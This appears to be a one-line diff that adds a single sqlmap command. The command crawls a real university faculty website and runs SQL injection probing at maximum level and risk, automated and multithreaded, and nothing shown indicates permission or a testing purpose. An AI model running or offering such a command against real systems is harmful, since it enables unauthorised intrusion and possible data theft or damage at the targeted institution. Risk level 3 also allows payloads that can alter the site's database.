@@ -1,0 +1,1 @@
+sqlmap -u https://teknik.trunojoyo.ac.id --crawl=3 --batch --level=5 --risk=3 --threads=10 -o 4.sqlmap
